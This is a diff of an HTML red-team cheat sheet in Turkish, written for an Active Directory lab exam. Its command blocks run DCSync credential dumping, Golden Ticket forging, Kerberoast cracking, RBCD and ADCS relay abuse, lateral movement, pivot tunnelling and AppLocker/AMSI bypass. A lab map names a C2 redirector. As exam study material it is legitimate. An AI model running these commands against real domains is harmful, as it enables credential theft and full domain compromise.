-    <div class="section-icon">ğŸ°</div>
+    <div class="section-icon">🏰</div>
     <div>
-      <span class="section-tag">05 â€” Active Directory / ACL / DCSync</span>
+      <span class="section-tag">05 - AD, ACL ve DCSync</span>
       <h2>AD Enumeration, ACL Abuse ve Domain Escalation</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">AD-1</span> ACL YollarÄ±</div>
+    <div class="card-title"><span class="badge">AD-1</span> ACL Yolları</div>
     <table class="decision-table">
-      <tr><th>Hak</th><th>Ne yapar?</th><th>KullanÄ±m</th></tr>
-      <tr><td>GenericAll / GenericWrite</td><td>Nesne Ã¼zerinde geniÅŸ yazma</td><td>Parola resetle, SPN ekle, RBCD yaz, attribute deÄŸiÅŸtir</td></tr>
-      <tr><td>WriteDACL</td><td>Nesne ACL'ini deÄŸiÅŸtir</td><td>Kendine GenericAll / DCSync hakkÄ± ekle</td></tr>
-      <tr><td>WriteOwner</td><td>Nesne sahibi ol</td><td>Sahip ol â†’ WriteDACL â†’ tam kontrol</td></tr>
-      <tr><td>ForceChangePassword</td><td>Parola resetle</td><td>Hedef kullanÄ±cÄ± parolasÄ±nÄ± bilmeden deÄŸiÅŸtir</td></tr>
-      <tr><td>AddMember / AddSelf</td><td>Gruba Ã¼ye ekle</td><td>Domain Admins / protected group Ã¼yeliÄŸi</td></tr>
+      <tr><th>Hak</th><th>Ne yapar?</th><th>Kullanım</th></tr>
+      <tr><td>GenericAll / GenericWrite</td><td>Nesne üzerinde geniş yazma</td><td>Parola resetle, SPN ekle, RBCD yaz, attribute değiştir</td></tr>
+      <tr><td>WriteDACL</td><td>Nesne ACL'ini değiştir</td><td>Kendine GenericAll / DCSync hakkı ekle</td></tr>
+      <tr><td>WriteOwner</td><td>Nesne sahibi ol</td><td>Sahip ol → WriteDACL → tam kontrol</td></tr>
+      <tr><td>ForceChangePassword</td><td>Parola resetle</td><td>Hedef kullanıcı parolasını bilmeden değiştir</td></tr>
+      <tr><td>AddMember / AddSelf</td><td>Gruba üye ekle</td><td>Domain Admins / protected group üyeliği</td></tr>
       <tr><td>ReadLAPSPassword / ReadGMSAPassword</td><td>Parola oku</td><td>LAPS/gMSA varsa</td></tr>
-      <tr><td>WriteSPN / AllowedToAct</td><td>Kerberos hedefi oluÅŸtur</td><td>Kerberoast / RBCD zinciri</td></tr>
+      <tr><td>WriteSPN / AllowedToAct</td><td>Kerberos hedefi oluştur</td><td>Kerberoast / RBCD zinciri</td></tr>
     </table>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>PowerView / AD</div>
@@ -733,21 +733,21 @@ Set-DomainUserPassword -Identity user -AccountPassword (ConvertTo-SecureString '
       <div class="tool-label primary"><span class="tool-dot"></span>DCSync</div>
       <pre>impacket-secretsdump 'DOMAIN/user:pass@DC_IP' -just-dc-user Administrator
 impacket-secretsdump 'DOMAIN/user:pass@DC_IP' -just-dc
-# Full: krbtgt + Administrator + tÃ¼m kullanÄ±cÄ± hash'leri
+# Full: krbtgt + Administrator + tüm kullanıcı hash'leri
 # krbtgt hash -> Golden Ticket; Administrator hash -> PtH / WinRM / SMB
 impacket-ticketer -nthash KRBTGT_NTHASH -domain-sid DOMAIN_SID -domain DOMAIN Administrator</pre>
     </div>
-    <div class="mini-note">DCSync iÃ§in kullanÄ±cÄ±nÄ±n domain Ã¼zerinde Replicating Directory Changes ve Replicating Directory Changes All yetkileri olmalÄ±. ACL zinciri varsa hedef hesabÄ±n parolasÄ±nÄ± sÄ±fÄ±rlayÄ±p bu yetkiyi kullanacak hale getirebilirsin.</div>
+    <div class="mini-note">DCSync için kullanıcının domain üzerinde Replicating Directory Changes ve Replicating Directory Changes All yetkileri olmalı. ACL zinciri varsa hedef hesabın parolasını sıfırlayıp bu yetkiyi kullanacak hale getirebilirsin.</div>
   </div>
 </div>
 
 <!-- KERB -->
 <div class="section" id="kerb">
   <div class="section-header">
-    <div class="section-icon">ğŸ«</div>
+    <div class="section-icon">🎫</div>
     <div>
-      <span class="section-tag">06 â€” Kerberos / Delegation / Tickets</span>
-      <h2>Kerberos SaldÄ±rÄ±larÄ±</h2>
+      <span class="section-tag">06 - Kerberos ve delegation</span>
+      <h2>Kerberos Saldırıları</h2>
     </div>
   </div>
 
@@ -760,32 +760,32 @@ impacket-GetUserSPNs DOMAIN/user:pass -dc-ip DC_IP -request
 
 hashcat -m 18200 asrep.txt wordlist.txt --rules-file /usr/share/hashcat/rules/best64.rule
 hashcat -m 13100 kerberoast.txt wordlist.txt --rules-file /usr/share/hashcat/rules/best64.rule
-# BazÄ± ortamlarda RC4/AES tÃ¼rÃ¼ne gÃ¶re mod deÄŸiÅŸir: 13100=RC4 TGS, 19600=AES128, 19700=AES256</pre>
+# Bazı ortamlarda RC4/AES türüne göre mod değişir: 13100=RC4 TGS, 19600=AES128, 19700=AES256</pre>
     </div>
   </div>
 
   <div class="card">
     <div class="card-title"><span class="badge">KERB-2</span> Delegation &amp; RBCD</div>
     <table class="decision-table">
-      <tr><th>TÃ¼r</th><th>Belirti</th><th>KullanÄ±m</th></tr>
-      <tr><td>Unconstrained</td><td>AccountNotDelegated=False; makinede TGT toplanÄ±r</td><td>Hedef sisteme eriÅŸ â†’ Rubeus dump / Mimikatz</td></tr>
-      <tr><td>Constrained (KCD)</td><td>msDS-AllowedToDelegateTo</td><td>S4U2Self + S4U2Proxy â†’ hedef SPN</td></tr>
+      <tr><th>Tür</th><th>Belirti</th><th>Kullanım</th></tr>
+      <tr><td>Unconstrained</td><td>AccountNotDelegated=False; makinede TGT toplanır</td><td>Hedef sisteme eriş → Rubeus dump / Mimikatz</td></tr>
+      <tr><td>Constrained (KCD)</td><td>msDS-AllowedToDelegateTo</td><td>S4U2Self + S4U2Proxy → hedef SPN</td></tr>
       <tr><td>Protocol Transition</td><td>TrustedToAuthForDelegation</td><td>Parola yerine S4U2Self ile bilet al</td></tr>
-      <tr><td>RBCD</td><td>msDS-AllowedToActOnBehalfOfOtherIdentity</td><td>SaldÄ±rgan bilgisayar hesabÄ± + S4U</td></tr>
+      <tr><td>RBCD</td><td>msDS-AllowedToActOnBehalfOfOtherIdentity</td><td>Saldırgan bilgisayar hesabı + S4U</td></tr>
     </table>
     <div class="tool-block">
-      <div class="tool-label primary"><span class="tool-dot"></span>getST Ã¶rnekleri</div>
+      <div class="tool-label primary"><span class="tool-dot"></span>getST örnekleri</div>
       <pre># Constrained delegation (protocol transition)
 impacket-getST -spn cifs/TARGET.DOMAIN -impersonate Administrator -dc-ip DC_IP 'DOMAIN/svc_krb:pass'
 
-# RBCD (attacker-controlled computer hesabÄ±)
+# RBCD (attacker-controlled computer hesabı)
 impacket-rbcd -action write -delegate-from 'ATTACKER$' -delegate-to 'TARGET$' -dc-ip DC_IP 'DOMAIN/user:pass'
-# LDAP signing nedeniyle rbcd aracÄ± hata verirse RSAT/PowerView/Set-ADComputer ile yaz
+# LDAP signing nedeniyle rbcd aracı hata verirse RSAT/PowerView/Set-ADComputer ile yaz
 impacket-getST -spn cifs/TARGET.DOMAIN -impersonate Administrator -dc-ip DC_IP 'DOMAIN/ATTACKER$:pass'</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>getST Ã§Ä±ktÄ±sÄ±ndaki `.ccache` dosyasÄ±nÄ± `KRB5CCNAME` ile kullan (`export KRB5CCNAME=...`). ÅÃ¼pheli/baÅŸarÄ±sÄ±z denemede dosyayÄ± sil, her denemeyi not et.</p>
+      <div class="protip-label">Not</div>
+      <p>getST çıktısındaki `.ccache` dosyasını kullanmak için `export KRB5CCNAME=...` yap. Başarısız denemede dosyayı sil ve her denemeyi not et.</p>
     </div>
   </div>
 </div>
@@ -793,15 +793,15 @@ impacket-getST -spn cifs/TARGET.DOMAIN -impersonate Administrator -dc-ip DC_IP '
 <!-- ADCS -->
 <div class="section" id="adcs">
   <div class="section-header">
-    <div class="section-icon">ğŸ“œ</div>
+    <div class="section-icon">📜</div>
     <div>
-      <span class="section-tag">07 â€” Active Directory Certificate Services</span>
-      <h2>ADCS SaldÄ±rÄ± Metodolojisi</h2>
+      <span class="section-tag">07 - ADCS</span>
+      <h2>ADCS Saldırı Metodolojisi</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">ADCS-1</span> KeÅŸif â†’ Ä°stismar AkÄ±ÅŸÄ±</div>
+    <div class="card-title"><span class="badge">ADCS-1</span> Keşif → İstismar Akışı</div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>Certipy</div>
       <pre># Bulgu (LDAPS hata verirse ldap scheme)
@@ -815,17 +815,17 @@ certipy-ad req -u user@domain -p 'pass' -ca CA_NAME -template TEMPLATE \
 certipy-ad auth -pfx administrator.pfx -dc-ip DC_IP -domain domain</pre>
     </div>
     <table class="decision-table">
-      <tr><th>ESC</th><th>KÄ±sa tanÄ±m</th><th>Not</th></tr>
-      <tr><td>ESC1</td><td>Enrollee supplies subject + client auth EKU</td><td>Herhangi bir kullanÄ±cÄ± adÄ±na sertifika</td></tr>
+      <tr><th>ESC</th><th>Kısa tanım</th><th>Not</th></tr>
+      <tr><td>ESC1</td><td>Enrollee supplies subject + client auth EKU</td><td>Herhangi bir kullanıcı adına sertifika</td></tr>
       <tr><td>ESC8</td><td>Web Enrollment HTTP NTLM relay</td><td>certsrv + coerced auth + ntlmrelayx --adcs</td></tr>
-      <tr><td>ESC15</td><td>Schema v1 template + ENROLLEE_SUPPLIES_SUBJECT</td><td>EKU eksikliÄŸi / application policy</td></tr>
-      <tr><td>DiÄŸer</td><td>ESC2/3/4/6/7/9/10/13</td><td>Åablon ACL, CA flag, issuance policy, relay</td></tr>
+      <tr><td>ESC15</td><td>Schema v1 template + ENROLLEE_SUPPLIES_SUBJECT</td><td>EKU eksikliği / application policy</td></tr>
+      <tr><td>Diğer</td><td>ESC2/3/4/6/7/9/10/13</td><td>Şablon ACL, CA flag, issuance policy, relay</td></tr>
     </table>
     <div class="tool-block">
-      <div class="tool-label secondary"><span class="tool-dot"></span>ESC8 relay taslaÄŸÄ±</div>
+      <div class="tool-label secondary"><span class="tool-dot"></span>ESC8 relay taslağı</div>
       <pre>impacket-ntlmrelayx -t http://DC_IP/certsrv/certfnsh.asp -smb2support --adcs --template Machine
 # Tetikleyici: printerbug / dfscoerce / PetitPotato / EFSRPC
-# Relay sonrasÄ± sertifika ile KDC'den TGT al â†’ LDAP/S4U/DCSync</pre>
+# Relay sonrası sertifika ile KDC'den TGT al → LDAP/S4U/DCSync</pre>
     </div>
   </div>
 </div>
@@ -833,17 +833,17 @@ certipy-ad auth -pfx administrator.pfx -dc-ip DC_IP -domain domain</pre>
 <!-- LATERAL / PIVOT -->
 <div class="section" id="lateral">
   <div class="section-header">
-    <div class="section-icon">ğŸ“¡</div>
+    <div class="section-icon">📡</div>
     <div>
-      <span class="section-tag">08 â€” Lateral Movement &amp; Pivot</span>
-      <h2>Yatay Hareket, Segment AÅŸma ve TÃ¼nelleme</h2>
+      <span class="section-tag">08 - Lateral ve pivot</span>
+      <h2>Yatay Hareket, Segment Aşma ve Tünelleme</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">LAT-1</span> EriÅŸim YollarÄ±</div>
+    <div class="card-title"><span class="badge">LAT-1</span> Erişim Yolları</div>
     <table class="decision-table">
-      <tr><th>Protokol</th><th>Port</th><th>Ã–rnek</th></tr>
+      <tr><th>Protokol</th><th>Port</th><th>Örnek</th></tr>
       <tr><td>WinRM</td><td>5985/5986</td><td>evil-winrm, nxc winrm, Invoke-Command</td></tr>
       <tr><td>SMB</td><td>445</td><td>psexec, smbexec, nxc smb</td></tr>
       <tr><td>WMI/RPC</td><td>135 + dynamic</td><td>wmiexec, wmic /node, Invoke-WmiMethod</td></tr>
@@ -851,20 +851,20 @@ certipy-ad auth -pfx administrator.pfx -dc-ip DC_IP -domain domain</pre>
       <tr><td>SSH</td><td>22</td><td>ssh, scp, port forwarding</td></tr>
     </table>
     <div class="tool-block">
-      <div class="tool-label primary"><span class="tool-dot"></span>WinRM / SMB Ã¶rnekleri</div>
+      <div class="tool-label primary"><span class="tool-dot"></span>WinRM / SMB örnekleri</div>
       <pre>evil-winrm -i TARGET_IP -u USER -p 'PASS' -d DOMAIN
 nxc winrm TARGET_IP -u USER -p 'PASS' -d DOMAIN -x whoami
 nxc smb DC_IP -u USER -p 'PASS' -d DOMAIN --shares
 impacket-wmiexec DOMAIN/USER:'PASS'@TARGET_IP 'whoami'</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Bir port kapalÄ±ysa hemen "yok" deme: firewall host bazlÄ± olabilir. AynÄ± servise baÅŸka bir host Ã¼zerinden (pivot) eriÅŸmeyi dene; segmentation sorularÄ±nda ilk bakÄ±lacak ÅŸey budur.</p>
+      <div class="protip-label">Not</div>
+      <p>Bir port kapalıysa hemen yok deme. Firewall host bazlı olabilir, aynı servise başka bir host üzerinden pivotla erişmeyi dene. Segmentasyon sorularında ilk bakılacak şey budur.</p>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">LAT-2</span> Pivot &amp; SOCKS TÃ¼neli</div>
+    <div class="card-title"><span class="badge">LAT-2</span> Pivot &amp; SOCKS Tüneli</div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>Chisel reverse SOCKS</div>
       <pre># Kali
@@ -885,33 +885,33 @@ ssh -D 1080 user@pivot
 # Chisel tek port forward
 chisel.exe client KALI_IP:8081 R:9000:INTERNAL_IP:9000</pre>
     </div>
-    <div class="mini-note">Ä°Ã§ segment servisleri yalnÄ±zca ikinci NIC Ã¼zerinden eriÅŸilebilir olabilir; DNS adÄ± doÄŸru Ã§Ã¶zÃ¼lse bile doÄŸrudan IP'ye rota yoksa pivot zorunludur.</div>
+    <div class="mini-note">İç segment servisleri yalnızca ikinci NIC üzerinden erişilebilir olabilir; DNS adı doğru çözülse bile doğrudan IP'ye rota yoksa pivot zorunludur.</div>
   </div>
 </div>
 
 <!-- PS / DEFENSE -->
 <div class="section" id="psdef">
   <div class="section-header">
-    <div class="section-icon">âš™ï¸</div>
+    <div class="section-icon">⚙️</div>
     <div>
-      <span class="section-tag">09 â€” PowerShell / .NET / Defense</span>
-      <h2>KÄ±sÄ±tlÄ± Ortam, JEA, SRP, AMSI ve Tool Mod</h2>
+      <span class="section-tag">09 - PowerShell, .NET ve savunma</span>
+      <h2>Kısıtlı Ortam, JEA, SRP, AMSI ve Tool Mod</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">PS-1</span> KÄ±sÄ±tlÄ± Ortam ve Bypass MantÄ±ÄŸÄ±</div>
+    <div class="card-title"><span class="badge">PS-1</span> Kısıtlı Ortam ve Bypass Mantığı</div>
     <table class="decision-table">
-      <tr><th>Kontrol</th><th>Ne engeller?</th><th>YaklaÅŸÄ±m</th></tr>
-      <tr><td>SRP / AppLocker</td><td>Allowlist dÄ±ÅŸÄ± exe/script Ã§alÄ±ÅŸtÄ±rma</td><td>System32 allowlist (LOLBin), kÃ¼tÃ¼phane/DLL, yetkili dizin, imzalÄ± binary</td></tr>
-      <tr><td>CLM (Constrained Language)</td><td>Add-Type, arbitrary .NET, bazÄ± cmdlet'ler</td><td>Proxy fonksiyonlar, JEA rol yetenekleri, allowlisted cmdlet parametreleri</td></tr>
-      <tr><td>AMSI</td><td>PowerShell/VBScript/JS iÃ§erik taramasÄ±</td><td>Bypass araÅŸtÄ±rmasÄ±; obfuscation; imzalÄ± binary loader</td></tr>
-      <tr><td>ScriptBlockLogging / Transcription</td><td>Komut ve Ã§Ä±ktÄ±larÄ±n loglanmasÄ±</td><td>Log farkÄ±ndalÄ±ÄŸÄ±; sadece gerekli komut; alternatif execution yollarÄ±</td></tr>
-      <tr><td>Defender / EDR</td><td>Ä°mza, davranÄ±ÅŸ, bellek</td><td>Tool modifikasyonu, imzasÄ±z/custom binary, in-memory .NET, test-Ã¶nce doÄŸrula</td></tr>
+      <tr><th>Kontrol</th><th>Ne engeller?</th><th>Yaklaşım</th></tr>
+      <tr><td>SRP / AppLocker</td><td>Allowlist dışı exe/script çalıştırma</td><td>System32 allowlist (LOLBin), kütüphane/DLL, yetkili dizin, imzalı binary</td></tr>
+      <tr><td>CLM (Constrained Language)</td><td>Add-Type, arbitrary .NET, bazı cmdlet'ler</td><td>Proxy fonksiyonlar, JEA rol yetenekleri, allowlisted cmdlet parametreleri</td></tr>
+      <tr><td>AMSI</td><td>PowerShell/VBScript/JS içerik taraması</td><td>Bypass araştırması; obfuscation; imzalı binary loader</td></tr>
+      <tr><td>ScriptBlockLogging / Transcription</td><td>Komut ve çıktıların loglanması</td><td>Log farkındalığı; sadece gerekli komut; alternatif execution yolları</td></tr>
+      <tr><td>Defender / EDR</td><td>İmza, davranış, bellek</td><td>Tool modifikasyonu, imzasız/custom binary, in-memory .NET, test-önce doğrula</td></tr>
     </table>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>JEA / CLM kontrolleri</div>
-      <pre># JEA endpoint kullanÄ±mÄ±
+      <pre># JEA endpoint kullanımı
 $cred = Get-Credential
 Enter-PSSession -ComputerName DC_IP -ConfigurationName JEA_NAME -Credential $cred
 Invoke-Command -ComputerName DC_IP -ConfigurationName JEA_NAME -Credential $cred -ScriptBlock { Get-Command }
@@ -924,9 +924,9 @@ Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Safer\CodeIdentifier
     </div>
     <div class="tool-block">
       <div class="tool-label secondary"><span class="tool-dot"></span>.NET / in-memory</div>
-      <pre># System32 .NET derleyici (allowlist iÃ§i)
+      <pre># System32 .NET derleyici (allowlist içi)
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /out:C:\Temp\t.exe C:\Temp\t.cs
-# Yetkili binary ile .NET yÃ¼kleme Ã¶rnekleri: installutil.exe, msbuild.exe, regsvr32.exe
+# Yetkili binary ile .NET yükleme örnekleri: installutil.exe, msbuild.exe, regsvr32.exe
 # Base64 PowerShell (execution policy bypass)
 powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
     </div>
@@ -936,35 +936,35 @@ powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
 <!-- EXAM DAY -->
 <div class="section" id="exam">
   <div class="section-header">
-    <div class="section-icon">â±ï¸</div>
+    <div class="section-icon">⏱️</div>
     <div>
-      <span class="section-tag">10 â€” Exam Day Playbook</span>
-      <h2>SÄ±nav GÃ¼nÃ¼: Zaman, KanÄ±t ve Rapor</h2>
+      <span class="section-tag">10 - Sınav günü</span>
+      <h2>Sınav günü: zaman, kanıt ve rapor</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">EXAM-1</span> SÄ±nav Kontrol Listesi</div>
+    <div class="card-title"><span class="badge">EXAM-1</span> Sınav Kontrol Listesi</div>
     <div class="flow-grid">
-      <div class="flow-step"><b>Ä°lk 10 dk</b><br>Kapsam/notlarÄ± oku; hedef listesi ve iletiÅŸim/baÅŸlangÄ±Ã§ kullanÄ±cÄ±sÄ±nÄ± doÄŸrula.</div>
-      <div class="flow-step"><b>KeÅŸif</b><br>Host + aÄŸ + AD haritasÄ±; not dosyanÄ± aÃ§; evidence dizinini oluÅŸtur.</div>
-      <div class="flow-step if"><b>Her 30 dk</b><br>ÃœÃ§ hedef belirle: ne deneyeceÄŸim, hangi kanÄ±tÄ± alacaÄŸÄ±m, tÄ±kanÄ±rsam ne yapacaÄŸÄ±m.</div>
-      <div class="flow-step win"><b>Son 30 dk</b><br>Yeni deneme baÅŸlatma; kanÄ±tlarÄ± dÃ¼zenle, flag'leri doÄŸrula, raporla.</div>
+      <div class="flow-step"><b>İlk 10 dk</b><br>Kapsam/notları oku; hedef listesi ve iletişim/başlangıç kullanıcısını doğrula.</div>
+      <div class="flow-step"><b>Keşif</b><br>Host + ağ + AD haritası; not dosyanı aç; evidence dizinini oluştur.</div>
+      <div class="flow-step if"><b>Her 30 dk</b><br>Üç hedef belirle: ne deneyeceğim, hangi kanıtı alacağım, tıkanırsam ne yapacağım.</div>
+      <div class="flow-step win"><b>Son 30 dk</b><br>Yeni deneme başlatma; kanıtları düzenle, flag'leri doğrula, raporla.</div>
     </div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>Rapor iskeleti</div>
-      <pre># Finding: KÄ±sa baÅŸlÄ±k
+      <pre># Finding: Kısa başlık
 - Etkilenen: host / servis / hesap
-- Ã–nkoÅŸul: gereken yetki / koÅŸul
-- AdÄ±m adÄ±m: komut + Ã§Ä±ktÄ± (evidence/...)
-- Etki: ne kazandÄ±m? (user/DA/flag)
-- Neden Ã§alÄ±ÅŸtÄ±: zayÄ±f yapÄ±landÄ±rma
-- Ã–neri: nasÄ±l kapatÄ±lÄ±r?
-- Not: baÅŸarÄ±sÄ±z denemeler ve nedenleri</pre>
+- Önkoşul: gereken yetki / koşul
+- Adım adım: komut + çıktı (evidence/...)
+- Etki: ne kazandım? (user/DA/flag)
+- Neden çalıştı: zayıf yapılandırma
+- Öneri: nasıl kapatılır?
+- Not: başarısız denemeler ve nedenleri</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>TakÄ±ldÄ±ÄŸÄ±n yerde panik yapma: mevcut yetkilerini listele, elindeki her credential'Ä± hangi hedefte kullanabileceÄŸini sor, enum'u tekrarla. Genelde Ã§Ã¶zÃ¼m, daha Ã¶nce gÃ¶rdÃ¼ÄŸÃ¼n ama not almadÄ±ÄŸÄ±n bir Ã§Ä±ktÄ±nÄ±n iÃ§indedir.</p>
+      <div class="protip-label">Not</div>
+      <p>Takıldığın yerde panik yapma: mevcut yetkilerini listele, elindeki her credential'ı hangi hedefte kullanabileceğini sor, enum'u tekrarla. Genelde çözüm, daha önce gördüğün ama not almadığın bir çıktının içindedir.</p>
     </div>
   </div>
 </div>
@@ -972,36 +972,35 @@ powershell -NoProfile -EncodedCommand &lt;BASE64_UTF16LE&gt;</pre>
 <!-- LAB MAP -->
 <div class="section" id="labmap">
   <div class="section-header">
-    <div class="section-icon">ğŸ—ºï¸</div>
+    <div class="section-icon">🗺️</div>
     <div>
-      <span class="section-tag">11 â€” Lab Quick Map</span>
-      <h2>Bu Lab Ä°Ã§in HÄ±zlÄ± Referans</h2>
+      <span class="section-tag">11 - Lab haritası</span>
+      <h2>Bu lab için hızlı referans</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">LAB-1</span> Topoloji &amp; EriÅŸim NoktalarÄ±</div>
+    <div class="card-title"><span class="badge">LAB-1</span> Topoloji &amp; Erişim Noktaları</div>
     <table class="decision-table">
-      <tr><th>BileÅŸen</th><th>Adres / Yol</th><th>Not</th></tr>
-      <tr><td>Kali</td><td>10.0.2.3</td><td>SSH: host 127.0.0.1:2223 â†’ 10.0.2.3:22</td></tr>
-      <tr><td>DC / WinServer25</td><td>10.0.2.4 / WIN-AHEKOF54CB1.lab.local</td><td>WinRM 5985 Kali'den bloklu; Win11'den eriÅŸilebilir</td></tr>
+      <tr><th>Bileşen</th><th>Adres / Yol</th><th>Not</th></tr>
+      <tr><td>Kali</td><td>10.0.2.3</td><td>SSH: host 127.0.0.1:2223 → 10.0.2.3:22</td></tr>
+      <tr><td>DC / WinServer25</td><td>10.0.2.4 / WIN-AHEKOF54CB1.lab.local</td><td>WinRM 5985 Kali'den bloklu; Win11'den erişilebilir</td></tr>
       <tr><td>Win11</td><td>10.0.2.5 / 10.10.0.5</td><td>Foothold; ikinci NIC LAB-INT pivot</td></tr>
-      <tr><td>InternalMgmt</td><td>http://10.10.0.4:8080/</td><td>YalnÄ±zca pivot ile eriÅŸilebilir</td></tr>
-      <tr><td>Staging / araÃ§lar</td><td>http://files.lab.local/tools/</td><td>SharpHound, Rubeus, Seatbelt, Certify, Mimikatz, PowerView, chisel, PrintSpoofer</td></tr>
-      <tr><td>C2 redirector</td><td>c2.lab.local:443 â†’ Sliver 127.0.0.1:8443</td><td>Nginx SNI stream</td></tr>
+      <tr><td>InternalMgmt</td><td>http://10.10.0.4:8080/</td><td>Yalnızca pivot ile erişilebilir</td></tr>
+      <tr><td>Staging / araçlar</td><td>http://files.lab.local/tools/</td><td>SharpHound, Rubeus, Seatbelt, Certify, Mimikatz, PowerView, chisel, PrintSpoofer</td></tr>
+      <tr><td>C2 redirector</td><td>c2.lab.local:443 → Sliver 127.0.0.1:8443</td><td>Nginx SNI stream</td></tr>
       <tr><td>ADCS</td><td>LAB-CA; http://10.0.2.4/certsrv/</td><td>ESC1/ESC15; HTTP 401 NTLM (ESC8)</td></tr>
-      <tr><td>JEA</td><td>JEA-Helpdesk @ DC</td><td>test.user baÄŸlanÄ±r; yetkisiz cmdlet reddedilir</td></tr>
-      <tr><td>Final snapshot</td><td>Kali v3 + v4, WinServer v3, Win11 v5</td><td>VirtualBox Manager â†’ Snapshot</td></tr>
+      <tr><td>JEA</td><td>JEA-Helpdesk @ DC</td><td>test.user bağlanır; yetkisiz cmdlet reddedilir</td></tr>
+      <tr><td>Final snapshot</td><td>Kali v3 + v4, WinServer v3, Win11 v5</td><td>VirtualBox Manager → Snapshot</td></tr>
     </table>
-    <div class="mini-note">Bu kart labÄ±n kendi hÄ±zlÄ± referansÄ±dÄ±r; sÄ±navda kullanÄ±lacak genel metodoloji iÃ§in yukarÄ±daki bÃ¶lÃ¼mlere ve 06/07 numaralÄ± Markdown dosyalarÄ±na bak.</div>
+    <div class="mini-note">Bu kart bu labın kendi hızlı referansı. Sınavda kullanacağın genel metodoloji için yukarıdaki bölümlere ve 06/07 numaralı dosyalara bak.</div>
   </div>
 </div>
 
 <div style="text-align:center; padding: 40px 0; color: var(--text-dim); font-family: 'Share Tech Mono', monospace; font-size: 11px; letter-spacing: 2px; border-top:1px solid var(--border); margin-top:40px;">
-  ybserin â€” CRTeamer Advanced Lab &nbsp;|&nbsp; Methodology Cheat Sheet &nbsp;|&nbsp; Offline / AI Yok &nbsp;|&nbsp; v1.0
+  ybserin | CRTeamer Advanced Lab | Metodoloji Cheat Sheet | Offline, AI yok | v1.0
 </div>
 
 </main>
-
 </body>
 </html>
